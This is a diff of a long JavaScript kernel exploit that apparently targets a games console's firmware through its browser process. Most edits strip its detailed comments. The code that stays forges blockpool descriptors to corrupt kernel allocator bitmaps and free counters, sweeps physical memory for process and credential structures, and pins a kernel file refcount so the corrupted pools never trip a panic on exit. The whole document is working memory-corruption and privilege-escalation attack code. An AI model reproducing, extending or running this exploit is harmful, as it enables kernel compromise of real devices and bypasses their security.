-  // [NSWEEP, SPACING] -- each pair spans ~0..255 MiB, so a smaller DMEM map
-  // costs DENSITY, never the band. Needs: 660 / 404 / 276 / 212 / 148 blocks.
-  // Every pair spans ~0..255 MiB; a smaller DMEM map costs DENSITY, never the
-  // band. Needs: 1172 / 660 / 404 / 276 / 212 / 148 blocks. A fresh boot's
-  // 1632-block run reaches the 1024-probe plan -- 1024 x 64 KiB sampled out of
-  // 256 MiB, four times Fire AC's density over the identical band.
-  // [NSWEEP, SPACING, PHYS0] -- contiguous windows aimed at the populated
-  // regions Fire AG measured THIS boot. Degrading tightens the window around
-  // the strongest evidence (94..96 MiB, where Fire W found five DMAP pointers
-  // in a row) instead of widening the spacing. NSWEEP stays a power of two so
-  // one descriptor still forges freeB exactly.
-  // ⭐ Fire AK aims EVERY plan at 0x5200000. Fire AJ measured the dense
-  // pages there -- 0x5220000 0x5230000 0x5260000 0x5270000 0x5280000
-  // 0x5290000 0x52c0000 0x52d0000 0x52e0000 all at 256/256 nonzero and
-  // 2600..3900 DMAP qwords each -- and eight of its proc candidates
-  // (0x52c8258 0x52c8cd8 0x52c9198 0x52ca558 0x52ed6e0 0x52f1c18
-  // 0x52f2518 0x52f2760) are inside the first 4 MiB of it. Only ONE
-  // confirmed proc is needed: p_list reaches every other one through the
-  // 16-page window cache. So a small band is no longer a small result, and
-  // the DMEM left after eight fires may only afford NSWEEP 64.
-  var SWEEP_PLANS = [[256, 0x10000, 0x5200000],   // 82..98 MiB
-                     [128, 0x10000, 0x5200000],   // 82..90 MiB
-                     [ 64, 0x10000, 0x5200000],   // 82..86 MiB, 8 candidates
-                     [ 32, 0x10000, 0x5200000]];  // 82..84 MiB
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+  var SWEEP_PLANS = [[256, 0x10000, 0x5200000],
+                     [128, 0x10000, 0x5200000],
+                     [ 64, 0x10000, 0x5200000],
+                     [ 32, 0x10000, 0x5200000]];
   var PLANTRY = [];
   for (var cI = 0; cI < SWEEP_PLANS.length && Z < 0; cI++) {
     NSWEEP   = SWEEP_PLANS[cI][0];
@@ -611,30 +611,30 @@
     _lv20[(_ak >>> 6)] = 1;
   }
     _kmaxF = (_descOf(NSWEEP - 1) >>> 6);
-  // ⭐⭐⭐ THE FREE-COUNTER FORGE -- the one descriptor Fire Z was missing.
-  //
-  // Fire Z imported ONE real block for W so bitmap B would hold no real set
-  // bit, planted 256 forged leaf bits, and the 654 still answered
-  // rc -1 errno 12 with W reading 0x0,0x0,0x0,0x1. So 82629CF0 gates on the
-  // COUNTER, not on the bitmap, and 826289E0's bts never touches it.
-  //
-  // Reading 8262CBB0 settles where that counter is, instead of guessing. Its
-  // 0x4010A802 arm copies out, in order:
-  //     out[0] = *(DWORD *)(pool + 76)   = pool+0x4C   -> freeB
-  //     out[1] = *(DWORD *)(pool + 72)   = pool+0x48   -> freeA
-  //     out[2] = *(DWORD *)(pool + 84)   = pool+0x54   -> activeB
-  //     out[3] = *(DWORD *)(pool + 80)   = pool+0x50   -> activeA
-  // and activeB at pool+0x54 is independently confirmed by Fire S, which set
-  // bit 63 of the qword at W+0x50 and measured activeB 0x0 -> 0x80000000 --
-  // bit 63 of that qword IS bit 31 of the dword at 0x54.
-  // The same function also shows why only a real import moves it:
-  //     v15 = size >> 16;  *(DWORD *)(pool + 76) += v15;
-  //
-  // freeB therefore sits at pool+0x4C, the HIGH dword of the qword at
-  // pool+0x48, and that qword is reachable by the very same bts:
-  //     0x8278 + idx*8 - 0x14000 = 0x48  =>  idx = 0x17BA
-  // so bit n of freeB is bit 32+n of that qword. W's freeB is 0 after the mmap
-  // borrows its single real block, so one descriptor ORs in exactly NSWEEP.
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
     FB_LOG2 = -1;
   for (var _fb = 0; _fb < 31; _fb++) if ((1 << _fb) === NSWEEP) FB_LOG2 = _fb;
     DESC_FB = FB_LOG2 < 0 ? 0
@@ -646,9 +646,9 @@
     state_live: (DESC_FB & 0x30000000) === 0x10000000,
     source: "8262CBB0 arm 0x4010A802: out[0] = *(DWORD *)(pool+76)",
     note: "NSWEEP must be a power of two so a single bit makes freeB exact" };
-  // one VA reservation big enough for V's NORD blocks and W's whole sweep
+
     NFORGE_PLAN = _ncnt(_leaf0) + _ncnt(_lv10) + _ncnt(_lv20);
-    NDESC_PLAN = 48 + NFORGE_PLAN + 1;   // 48 wrap + forged tree + freeB
+    NDESC_PLAN = 48 + NFORGE_PLAN + 1;
     KMIN_FORGE = DESC0 >>> 6;
     KMAX_FORGE = _kmaxF;
   r.E_aim = { mode: "RECON", spacing: h32(SPACING), n_sweep: NSWEEP,
@@ -668,31 +668,31 @@
        + "prefix from kernel_1404.elf on disk. One hit gives the kernel's "
        + "PHYSICAL base exactly (probe_phys - delta) and with it the slide -- "
        + "after which allproc and our ucred are direct reads, with no search." };
-  // NORD is NOT a hand-picked 280 any more: V has to hold at least as many
-  // active blocks as the 655 walks descriptor slots.
-    NORD = NDESC_PLAN + 8;   //
-    //
-    NEED = NP * NORD + 1 + 25;   // W takes ONE real block
 
-  // ---- NEITHER Z NOR ORD0 IS A CONSTANT, and Fire X run 1 proved it ------
-  // Run 1 halted with q=null on a free map of [0xea0 +468] and [0x1469 +151]:
-  // 0x1074..0x1468 is held by eight fires' worth of pools that the
-  // drain-before-close rule requires be left open, so the old hardcoded
-  // Z = q*64+52 landed 12 blocks past the end of run 1 and the old
-  // ORD0 = q*64+64 landed inside the held region for EVERY q in 0x41..0x4B.
-  //
-  // Reading the arming order shows neither constant carries a requirement:
-  //   * Z only has to put 12 free blocks inside leaf qword q, and the OOB bit
-  //     (Z+1) has to be LOWER in that qword than the legitimate prime bit
-  //     (Z+9), because V's tzcnt descent takes the lowest set bit and we need
-  //     it to take the forged one. The offset of the span inside the qword is
-  //     free. (f3_qword and f5_prime_hi are exactly these two conditions.)
-  //   * ORD0 feeds V's bitmap B through a SEPARATE import, and that bitmap
-  //     index is ABSOLUTE: J = (pa - 0x2000000000) >> 16, with pool_lo fixed
-  //     at pool creation by 82628050 -- measured, not taken from the first
-  //     import -- so ORD0 below Z cannot make the index negative. It only has
-  //     to be NEED free blocks that do not overlap Z..Z+11.
-  // The proven above-the-qword position is still tried first.
+
+    NORD = NDESC_PLAN + 8;
+
+    NEED = NP * NORD + 1 + 25;
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
     r.E_search = { runs_used: RUNS.length, need: NEED, tried: [], chosen: null };
     for (var qc = Q_LO; qc <= Q_HI && Z < 0; qc++) {
       if ((0x17BF + qc) > IDX_CEIL) break;
@@ -702,25 +702,25 @@
         if ((zc + 11) > (qc * 64 + 63)) break;
         if (zc < R0) continue;
         if (!rFree(zc, 12)) continue;
-        // The gate block is PART OF THE PLAN. Jg = idxA*64 + bo + 1 and the
-        // gate region was enumerated live above, so this is pure arithmetic --
-        // no ioctl inside the search. An offline simulation of the fresh-boot
-        // map showed why it matters: q = 0x41 with bo = 0 puts Jg at 0x60001
-        // and the measured free run starts at 0x60002, so the obvious plan is
-        // one block short and would have burned the reboot on f7_any_gate.
+
+
+
+
+
+
         if (GRUN !== null) {
           var _jgc = (((0x17BF + qc) * 64) + ((zc + 1) & 63)) >>> 0;
           if (_jgc < GRUN.lo || _jgc > GRUN.hi) continue;
         }
-        // ⭐ PROTECT THE PRIME WINDOW. Q_LO*64..Q_HI*64+63 is the ONLY place a
-        // prime can live, it is ~700 blocks wide, and a fire needs 12 of them --
-        // yet Fire AG spent 634 of them on V's ordinary import because the
-        // "proven position" q*64+64 is tried first. ORD0 below the prime is
-        // proven safe (Fire X run 2 fired with ORD0 = 0xea0 < Z = 0x1050; the
-        // bitmap-B index is ABSOLUTE, J = (pa - pool_lo) >> 16, pool_lo fixed at
-        // pool creation by 82628050). So every run start AND every run's
-        // top-NEED slot is offered, ordered so placements that miss the prime
-        // window come first. That is what turns one fire per boot into several.
+
+
+
+
+
+
+
+
+
         var PW_LO = Q_LO * 64, PW_HI = Q_HI * 64 + 63;
         var candRaw = [];
         for (var cr0 = 0; cr0 < RUNS.length; cr0++) {
@@ -766,9 +766,9 @@
       fits: Z >= 0 });
   }
   r.E_plan_tries = PLANTRY;
-  // ---- and now confirm the winner LIVE, the same ioctl count the proven
-  // fires already ran: the enumerated runs decided the search, the device
-  // decides the plan.
+
+
+
   var liveOK = Z >= 0;
   if (liveOK) for (var fz = 0; fz < 12 && liveOK; fz++)
     if (!jFree(Z + fz)) liveOK = false;
@@ -779,17 +779,17 @@
   if (!liveOK) { q = -1; Z = -1; ORD0 = -1; }
   var idxA = Z < 0 ? -1 : (0x17BF + q) >>> 0;
 
-  // ===== THE GATE BLOCK IS PART OF THE PLAN, NOT AN AFTERTHOUGHT ==========
-  // Fire AD halted on f7_any_gate with every other assertion green. The gate
-  // import needs ONE real block of its own, at
-  //     Jg = idxA*64 + ((Z+1) & 63)   =   idxA*64 + bo + 1
-  // and the live dmem query said 0x60483 is not free. Jg moves exactly one
-  // block per bit offset, and bo is the one degree of freedom the search had
-  // left unconstrained -- so it is made to answer to the DEVICE instead of to
-  // the enumerated map. q is NOT varied: 0x41..0x7F is the whole derived
-  // window and only q = 0x53 has free prime blocks this boot (q = 0x40 would
-  // put idxA>>6 at 0x5F and move the gate's lvl1 write off A+0x10578).
-  // Every alternative keeps f3_qword, f5_prime_hi and the no-overlap rule.
+
+
+
+
+
+
+
+
+
+
+
   r.E_gate_search = { base: null, n_tried: 0, tried: [], chosen: null };
   if (Z >= 0) {
     var Zbase = q * 64, boNow = Z - Zbase, okGate = false;
@@ -799,8 +799,8 @@
       var zc2 = Zbase + gb;
       if ((zc2 + 11) > (Zbase + 63)) break;
       if (zc2 < R0) continue;
-      if (((zc2 + 9) & 63) <= ((zc2 + 7) & 63)) continue;        // f5_prime_hi
-      if (!((ORD0 + NEED) <= zc2 || ORD0 > (zc2 + 11))) continue; // no overlap
+      if (((zc2 + 9) & 63) <= ((zc2 + 7) & 63)) continue;
+      if (!((ORD0 + NEED) <= zc2 || ORD0 > (zc2 + 11))) continue;
       if (!rFree(zc2, 12)) continue;
       var jg2 = (idxA * 64 + ((zc2 + 1) & 63)) >>> 0;
       if (GRUN !== null && (jg2 < GRUN.lo || jg2 > GRUN.hi)) continue;
@@ -827,10 +827,10 @@
     }
   }
 
-  // the triple probe descriptor
+
   var IDX_W = 0x17BB, BIT_W = 0x3F;
-  var ST_LIVE = 0x10000000;   // 82628850's mandatory block-state field
-  var DESC_W = (ST_LIVE | (IDX_W << 6) | BIT_W) >>> 0;    // 0x1005EEFF
+  var ST_LIVE = 0x10000000;
+  var DESC_W = (ST_LIVE | (IDX_W << 6) | BIT_W) >>> 0;
 
   var PR = [];
   if (Z >= 0) for (var pi0 = 0; pi0 < NP; pi0++) {
@@ -850,29 +850,29 @@
   var gFree = 0;
   for (var uj = 0; uj < PR.length; uj++) if (PR[uj].Hgate_free) gFree++;
 
-  // DERIVED, NOT HARDCODED: W's VA reservation must cover the sweep's len.
-  // Fire AA died exactly here. mp(Wfd, 0x1000000) was written when NSWEEP was
-  // 256; the adaptive loop then chose 512, so 82629CF0's gate
-  //     *(_QWORD *)(entry + 40) - va >= len        (vm_map_entry.end, +40)
-  // failed and the syscall returned the PRESET v2 = 22 without ever calling
-  // 82629EB0 -- which is why no ENOMEM/EINVAL immediate exists in that subtree.
-  // ⭐ Fire AJ: the 654 can be re-issued as often as we like (8262A4B0
-  // unmaps nothing, 82628580 only borrows and returns an 8 KiB bplbuf), so
-  // the ONLY finite resource in a re-aim round is VA inside W's single mmap.
-  // Reserve the sweep plus a re-aim budget up front; the 654 gate is
-  // entry->end - va >= len, which is exactly what killed Fire AA.
-  // ⛔ Fire AK run 1 halted here: REAIM_BLOCKS 2048 asked blockpool mmap
-  // for 0x8400000 (132 MiB) and it answered ENOMEM, while Fire AJ's
-  // 0x5000000 (80 MiB) succeeded. The ceiling is a property of the pool, not
-  // a constant I get to pick -- so TRY a ladder and keep the largest length
-  // the device actually grants. A failed mmap costs no DMEM, so the ladder is
-  // free; a hardcoded length is not. (Same lesson as Fire AA's EINVAL.)
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
   var WMAP_TRY = [(NSWEEP + 1216) * 0x10000,
                   (NSWEEP +  512) * 0x10000,
                   (NSWEEP +  128) * 0x10000,
                   (NSWEEP +   16) * 0x10000,
                    NSWEEP         * 0x10000];
-  var WMAPLEN = WMAP_TRY[0];                     // revised at mmap time
+  var WMAPLEN = WMAP_TRY[0];
 
   r.E_plan = {
     free_runs: runs, R0: h32(R0), run_blocks: RN,
@@ -909,8 +909,8 @@
     f5_prime_hi:    Z >= 0 && ((Z + 9) & 63) > ((Z + 7) & 63),
     f6_gate_lands:  Z >= 0 && (0x8278 + idxA*8 - 0x14000) === (0x70 + q*8),
     f7_any_gate:    gFree > 0,
-    // the old f13 demanded forged k < W's real leaf qword. W now holds no real
-    // free bit at all, so the bound is purely W's object, checked three ways.
+
+
     f13_leaf_in_obj:  (0x8278 + KMAX_FORGE * 8) < 0x10480,
     f13_lvl1_in_obj:  (0x10278 + (KMAX_FORGE >>> 6) * 8) < 0x10480,
     f13_lvl2_bit_ok:  (KMAX_FORGE >>> 6) <= 63,
@@ -962,7 +962,7 @@
   CK("PLAN-OK", "q=" + h32(q) + " Z=" + h32(Z) + " idxA=" + h32(idxA)
      + " ORD0=" + h32(ORD0) + " gates " + gFree + "/" + NP);
 
-  // ========================== helpers ================================
+
   var CNT = alloc(0x20);
   function cnt(fd){
     CNT.u8.fill(0xAA);
@@ -985,24 +985,24 @@
     return { rc: rc, errno: rc ? E() : 0, req: hx(qa.hi, qa.lo),
              got: hx(REC.dv.getUint32(0x0c,true), REC.dv.getUint32(0x08,true)) };
   }
-  // BIG is V's blockpool VA reservation and 654 cannot map past it.
-  // Fire V's first run died exactly here: NORD 72 asks for 0x480000 while
-  // BIG was 0x400000, so the 654 returned -1 with freeB still 0x48.
-  var BIG = BIGVA, PROT = 0x33, SHR = 1;      // covers NORD and NSWEEP
+
+
+
+  var BIG = BIGVA, PROT = 0x33, SHR = 1;
   function mp(fd, len){
     var m = callAddr(WANT[477].addr, 0, len, PROT, SHR, fd, 0);
     if ((m.lo|0) === -1) return { ok:false, errno:E() };
     return { ok:true, va:new int64(m.lo, m.hi), raw:hx(m.hi, m.lo) };
   }
-  // A 128 MiB reservation is a CONSTANT, and fire AT died on it: A's import
-  // returned 0 and its mmap answered errno 12. W already walks a ladder for
-  // this; A and V get the same one. Rung 0 is the proven 0x8000000, so a
-  // process with the hole left behaves exactly as every earlier fire did.
+
+
+
+
   var BIG_TRY = [0x8000000, 0x6000000, 0x5000000, 0x4000000,
                  0x3000000, 0x2000000, 0x1800000, 0x1400000,
                  0x1000000, 0x800000, 0x400000, 0x200000, 0x100000];
-  // A's ladder runs the other way: smallest first, so it leaves the big
-  // hole behind for V. Rung 0 is 0x200000 == 16x A's largest use (0x20000).
+
+
   var SMALL_TRY = [0x200000, 0x400000, 0x800000, 0x1000000, 0x2000000];
   function mpS(fd, tag){
     var out = { ladder: [], ok: false, floor: "0x20000" };
@@ -1020,10 +1020,10 @@
   }
   function mpL(fd, floor, tag){
     var out = { ladder: [], floor: h32(floor), ok: false };
-    // ASCENDING, not descending. V's 654 maps exactly NORD * 0x10000 and a
-    // larger reservation buys it nothing, while W's re-aim budget IS its
-    // reservation length -- so V takes the smallest rung that clears its
-    // floor and leaves the rest of the address space to W.
+
+
+
+
     for (var li = BIG_TRY.length - 1; li >= 0; li--) {
       var ln = BIG_TRY[li];
       if (ln < floor) continue;
@@ -1048,38 +1048,38 @@
 
   var pools = [], keep = [], out = {}, srLeft = [];
   function srNote(f){ if (srLeft.indexOf(f) < 0) srLeft.push(f); }
-  // ============ SR -- SAFE RELEASE OF THE POOLS LEFT OPEN ============
-  // sub_FFFFFFFF82627DA0 (vm_blockpool.c:546) is the pool destructor. The
-  // fileops close 8262CF30 reaches it through fdrop when the last reference
-  // goes, which at process death is fdescfree:
-  //     8262cf37  mov rdi,[rax]          ; fp->f_data = the pool
-  //     8262cf3a  mov qword [rax],0
-  //     8262cf46  lock xadd [rdi+58h],eax ; eax = -1
-  //     8262cf4b  cmp eax,1
-  //     8262cf50  call 82627DA0
-  // and the destructor's first act, after ORing bitmap B (pool+0x8278) into
-  // bitmap A (pool+0x70), is this branch:
-  //     82627de6  mov  eax,[r13+4Ch]     ; freeB
-  //     82627dea  add  eax,[r13+48h]     ; + freeA
-  //     82627dee  test eax,eax
-  //     82627df0  jle  82627F23          ; -> straight to the unlink
-  // Taking that jle skips the ENTIRE release walk. Not taking it makes the
-  // destructor tzcnt down the bitmap and call 82478320 once per block, with
-  // pool+0x38 as the base -- and V's freeB is a forged 0x364 with no real
-  // blocks behind it while W's base carries our 48-bit wrap, so those calls
-  // answer 2 and 823107F0 panics "failed to free DMEM: %d".
-  //
-  // MEASURED ON HARDWARE 2026-12-05: HEN installed, wrote /data/hen, ran
-  // every patch, notified "Welcome to HEN 2.2.0 BETA", then restarted
-  // SceShellUI. The WebProcess died, fdescfree ran this destructor, and the
-  // console printed "anic: failed to free DMEM: 2" and rebooted. The HEN run
-  // was clean; the EXIT was not. This is the 14.04 counterpart of 14.02's
-  // step 12, which pinned inm_refcount so inm_release could never take its
-  // free branch -- same shape: neutralise the lethal branch, close nothing.
-  //
-  // The object is identified by IDENTITY, not by shape: the four counters
-  // read through the physical window must be byte-equal to the four the
-  // kernel's own 0x4010A802 arm copies out for that same fd.
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
   var sr = { ran: false, recs: [], done: {}, VERDICT: "NOT-RUN", SAFE: false };
   var srEV = null;
   var srEvict = function () {
@@ -1089,19 +1089,19 @@
     for (var q2 = 0; q2 < u8.length; q2 += 64) u8[q2] = 1;
     return acc;
   };
-  // ---- KVA -> physical ---------------------------------------------
-  // The pool object is malloc(66688) (82628050 step: 0x10480 bytes, which is
-  // also why bitmap B ends exactly at the object's last byte). 66688 is far
-  // above UMA's largest zone, so malloc takes the kmem_malloc path and hands
-  // back KVA, not direct-map memory. MEASURED fire BD: f_data for fd52 and
-  // fd51 read 0xffffff800bde4000 and 0xffffff800bdd0000 while every small
-  // object we touch -- proc, ucred, filedesc, struct file, fd_ofiles -- is
-  // 0xffffe9e8......... So a DMAP subtraction is wrong here and a page-table
-  // walk is required.
-  // pmap_activate (82262C40) is  mov rcx,[rax+200h] ; mov cr3,rcx , so the
-  // qword at p_vmspace+0x200 is loaded straight into CR3 and IS the physical
-  // address of our PML4; pmap_pinit copies the kernel's upper half into every
-  // user pmap, so our own PML4 resolves kernel VAs.
+
+
+
+
+
+
+
+
+
+
+
+
+
   var srCR3 = -1;
   function srIdx(hi, lo, sh) {
     if (sh >= 32) return (hi >>> (sh - 32)) & 0x1ff;
@@ -1131,7 +1131,7 @@
     o.ok = true;
     return o;
   }
-  // ---- the stage itself, callable more than once --------------------
+
   function srRun(fdList, tag) {
     try {
       var RAx = out.RAref;
@@ -1157,36 +1157,36 @@
       sr.ran = true;
       var MAPPf = RAx.MAPP, QWf = RAx.QWR, DHx = RAx.DHI;
 
-      // =================================================================
-      // WHY THIS STAGE NO LONGER TOUCHES THE POOL OBJECT AT ALL
-      //
-      // The pool is malloc(66688) -> kmem_malloc -> a KVA, so reaching it
-      // needs a four-level page-table walk, and every level costs reaim
-      // rounds that the engine ran out of twice (fire BG: "level 1 table
-      // page: freeB 0x0 != wanted 0x1").
-      //
-      // But the destructor is only ever reached through
-      //   fdescfree -> closef -> fdrop -> (f_count hits 0) -> _fdrop
-      //     -> fo_close == 8262CF30
-      //         8262cf37  mov rdi,[rax]            ; fp->f_data = the pool
-      //         8262cf46  lock xadd [rdi+58h],eax  ; pool refcount
-      //         8262cf4b  cmp eax,1
-      //         8262cf50  call 82627DA0            ; the DMEM release walk
-      // so pinning the FILE's refcount stops the chain one step earlier,
-      // and struct file is a UMA object -- a DMAP pointer, reachable with
-      // no walk whatsoever. This is 14.02's move (pin the refcount, close
-      // nothing) applied to the object that is actually in reach.
-      //
-      // THE LAYOUT IS MEASURED, NOT ASSUMED. finit == 822C5680 is
-      //     mov [rdi],rcx / mov [rdi+24h],esi / mov [rdi+20h],dx
-      //     xchg r8,[rdi+8]
-      // => f_data +0x00, f_ops +0x08, f_type +0x20 (word), f_flag +0x24;
-      // and blockpool_create == 82628050 calls
-      //     finit(fp, flag, 17, pool, off_FFFFFFFF83C77D10)
-      //     __sync_fetch_and_add(fp + 40, -1)
-      // => f_type is exactly 17, f_ops is exactly off_FFFFFFFF83C77D10
-      //    (rva 0x1A77D10), and f_count is at +0x28 (= 40).
-      // =================================================================
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
       var FOPS = -1;
       if (out.KXSELF && out.KXSELF.txt)
         FOPS = (((out.KXSELF.txt >>> 0) + 0x1A77D10) >>> 0);
@@ -1197,7 +1197,7 @@
       var srBad = 0, srRun_n = 0;
       for (var sv = 0; sv < sr.recs.length; sv++) sr.recs[sv]._live = false;
 
-      // ---- PASS 1: resolve fd -> struct file, DMAP only ---------------
+
       for (var si = 0; si < fdList.length; si++) {
         var sfd = fdList[si];
         if (sr.done["f" + sfd]) continue;
@@ -1231,11 +1231,11 @@
         rec._live = true;
       }
 
-      // ---- PASS 2: evict, identify, pin -------------------------------
-      // MEASURED fire BG: fd53's window answered activeB 0x337 while the
-      // ioctl bracketed it 0x338 .. 0x338 -- BELOW both, so that was a
-      // stale clean cache line, not drift. Every read below is taken
-      // after an 8 MiB WB stream.
+
+
+
+
+
       srEvict();
       for (var sj = 0; sj < sr.recs.length; sj++) {
         var rec2 = sr.recs[sj];
@@ -1276,10 +1276,10 @@
         srEvict();
         rec2.after = h32(p.read4(fB.add32(0x28)) >>> 0);
 
-        // Kernel-side proof that the dword we wrote IS f_count: dup(2)
-        // takes a reference through a completely different code path, so
-        // the value must come back exactly one higher, and close() must
-        // put it back. A stale line or a wrong offset cannot do that.
+
+
+
+
         rec2.dup = null; rec2.DUPPROOF = null;
         if (WANT[41] && WANT[6]) {
           var dfd2 = callAddr(WANT[41].addr, sfd2).i32 | 0;
@@ -1334,7 +1334,7 @@
   try {
     var rows = [], WIN = null;
 
-    // ---- the mapped neighbourhood -----------------------------------
+
     var gpool = [];
     for (var g = 0; g < 44; g++) {
       var gf = callAddr(WANT[653].addr, 0).i32|0;
@@ -1366,13 +1366,13 @@
       row.groom = "shared run of " + gpool.length + " pools, NONE closed "
                 + "-- A/V/W come from fresh ascending slab space";
 
-      // three pools, opened back to back, so the qcache hands out adjacent slots
+
       var Afd = callAddr(WANT[653].addr, 0).i32|0;
       var Vfd = callAddr(WANT[653].addr, 0).i32|0;
       var Wfd = callAddr(WANT[653].addr, 0).i32|0;
       row.fds = { A: Afd, V: Vfd, W: Wfd };
-      // pushed in reverse so the teardown walks the run from the top down,
-      // which frees a slab only after the slab above it is already gone.
+
+
       if (Wfd >= 0) pools.push(Wfd);
       if (Vfd >= 0) pools.push(Vfd);
       if (Afd >= 0) pools.push(Afd);
@@ -1416,7 +1416,7 @@
       if (row.A.map654 !== 0) { row.SKIP = "A 654";
         CK("PAIR-SKIP", "pair " + P.pair + " A 654 rc " + row.A.map654);
         rows.push(row); continue; }
-      // marker well clear of descriptor[0..7] at Ava+0..0x1C
+
       p.write4(am.va.add32(0x400), (0xA0DE0000 | P.pair) >>> 0);
       row.A.marker = h32(p.read4(am.va.add32(0x400)));
       row.A.base_before_V = dws(am.va, 16);
@@ -1457,8 +1457,8 @@
       row.V.c3 = cnt(Vfd);
       CK("V-654-DONE", "pair " + P.pair + " rc " + row.V.map654 + " V " + row.V.c3);
 
-      // eight snapshots: the userland view of the page is not coherent on the
-      // first read -- Fire L saw lanes 2 and 3 only, and only on read 2.
+
+
       var snaps = [], hits = {}, nhit = 0;
       for (var sn = 0; sn < 8; sn++) {
         var sx = dws(am.va, 16);
@@ -1493,20 +1493,20 @@
       + " close). [V+0x138] is the page A maps at Ava+0, so 826289E0 now takes "
       + "descriptors written from userland.";
 
-    // ===================== THE RELEASE WRAP ==========================
-    // Replaces Fire S's single-bit triple probe. Same index family, proven
-    // live: 0x1005EEFF -> idx 0x17BB -> W+0x50 set bit 31 of W's activeB.
+
+
+
     var IDX_B = 0x17B7;
     var WRAP = [];
     for (var wb0 = 0x10; wb0 <= 0x3F; wb0++)
       WRAP.push((ST_LIVE | (IDX_B << 6) | wb0) >>> 0);
-    var NWRAP = WRAP.length;                  // 48 -> [W+0x30] |= 0xFFFF...0000
-    var BB = 0x2800;                 // idx 0x2800 + k = qword k of W's bitmap B
-    // ---- CONTIGUOUS, AIMED. Fire X used desc = pn*32+1, a 2 MiB-spaced
-    // sample; Fire Y uses desc = DESC0 + pn so the 654 maps one unbroken
-    // 11.875 MiB window at AIM_PHYS. f13_kmax already asserted that every
-    // forged k is strictly below W's real leaf qword, so nothing is truncated
-    // here -- the plan either passed the gate or nothing fired at all.
+    var NWRAP = WRAP.length;
+    var BB = 0x2800;
+
+
+
+
+
     var JW_REAL = PR.length ? PR[0]._Jw : -1;
     var NPROBE = NSWEEP;
     var PROBES = [], leafSeen = {}, lvl1Seen = {}, lvl2Seen = {};
@@ -1520,9 +1520,9 @@
       lvl1Seen[(0x1000 + (kk2 >>> 6)) + ":" + (kk2 & 63)] = [0x1000 + (kk2 >>> 6), kk2 & 63];
       lvl2Seen[(kk2 >>> 6)] = kk2 >>> 6;
     }
-    // lvl2 first, then lvl1, then the leaves. Order does not matter for
-    // correctness -- 826289E0's propagation on a zero qword writes into V's
-    // own slab slack, never into W -- but it keeps the dump readable.
+
+
+
     var fl2 = [], fl1 = [], flf = [];
     for (var z2 in lvl2Seen)
       fl2.push((ST_LIVE | ((BB + 0x1040) << 6) | lvl2Seen[z2]) >>> 0);
@@ -1533,8 +1533,8 @@
     for (var a2 = 0; a2 < fl2.length; a2++) WRAP.push(fl2[a2]);
     for (var a1 = 0; a1 < fl1.length; a1++) WRAP.push(fl1[a1]);
     for (var af = 0; af < flf.length; af++) WRAP.push(flf[af]);
-    // the free-counter forge goes in last; 826289E0 walks the array in order
-    // and these bits are independent, so position is free.
+
+
     WRAP.push(DESC_FB);
     var NFORGE = WRAP.length - NWRAP;
     out.A_forge_shape = { n_probe: NPROBE, lvl2: fl2.length, lvl1: fl1.length,
@@ -1568,21 +1568,21 @@
          + h32(KMAX_FORGE) + " is handed out ascending whatever its position "
          + "-- the reach bound is W's 0x10480 object, i.e. k <= 0xfff." };
 
-    // ===================== THE TRIPLE PROBE ==========================
+
     if (WIN !== null) {
       keep.push(WIN.Afd); keep.push(WIN.Vfd); keep.push(WIN.Wfd);
       var TP = { desc: h32(DESC_W),
         aim: "V+0x" + (0x8278 + IDX_W*8).toString(16) + " = W+0x50, bit 63 "
            + "= bit 31 of activeB; the destructor never reads activeB",
         W_before: cnt(WIN.Wfd), V_before: cnt(WIN.Vfd), A_before: cnt(WIN.Afd) };
-      // ---- W gets its real blocks and its VA reservation FIRST ----
-      // The blockpool mmap BORROWS a block out of bitmap B. Doing it before
-      // the 655 means that borrow eats a REAL block (leaf qword 0x44+) and
-      // leaves every forged bit intact, with freeB == NPROBE for the sweep.
-      // ⭐ ONE real block, not NPROBE+1. The mmap below borrows it into
-      // activeA, so bitmap B is left with NO real set bit and the tzcnt descent
-      // has nothing to prefer over a forged bit at ANY leaf qword. That is what
-      // lifts the reach from 246 MiB to the W-object bound of 16 GiB.
+
+
+
+
+
+
+
+
       var WPRE = { ok: false, want: 1,
         why: "one real block: the mmap borrows it, bitmap B ends up empty of "
            + "real bits, so forged bit position stops mattering" };
@@ -1592,9 +1592,9 @@
         WPRE.err = "W import errno " + WPRE.imp.errno;
         CK("WPRE-FAIL", WPRE.err);
       } else {
-        // walk the ladder down until the pool grants one. Every rung is
-        // >= NSWEEP*0x10000, so the sweep's own 654 can never be starved by
-        // this; only the re-aim budget shrinks.
+
+
+
         WPRE.ladder = [];
         for (var wl = 0; wl < WMAP_TRY.length; wl++) {
           var wtry = mp(WIN.Wfd, WMAP_TRY[wl]);
@@ -1619,9 +1619,9 @@
       }
       out.B_wpre = WPRE;
 
-      // overwrite descriptor[0..47] with the wrap descriptors. The gate
-      // verdict already read V's legitimate 0x1f00XXXX out of this page, so
-      // the alias is proven before anything is forged.
+
+
+
       TP.legit_first8 = dws(WIN.Ava, 8);
       for (var wi = 0; wi < WRAP.length; wi++)
         p.write4(WIN.Ava.add32(wi * 4), WRAP[wi]);
@@ -1638,7 +1638,7 @@
       TP.wrote2 = TP.wrap_readback[0];
       TP.desc = h32(WRAP[0]);
       TP.desc_array = TP.wrap_readback.slice(0, 8);
-      // every forged dword must carry state 01, or 82628850 panics on 10/11
+
       var stbad = [];
       for (var wk = 0; wk < WRAP.length; wk++)
         if ((WRAP[wk] & 0x30000000) !== 0x10000000) stbad.push(h32(WRAP[wk]));
@@ -1665,8 +1665,8 @@
                             WRAP.length * 0x10000, 0).i32|0;
         TP.errno655 = TP.rc655 === 0 ? 0 : E();
         TP.arr_after = dws(WIN.Ava, 8);
-        // 82628850 clears each descriptor it emits. desc[0] == 0 means the
-        // forged dword really did reach 826289E0.
+
+
         TP.EMITTED = (TP.arr_before[0] === h32(DESC_W)) && (TP.arr_after[0] === "0x0");
         if (TP.rc655 !== 0) TP.errno655 = E();
         TP.W_after = cnt(WIN.Wfd);
@@ -1693,10 +1693,10 @@
       }
       out.G_triple = TP;
 
-      // the kept pools carry phantom free counts with no matching bit, so they
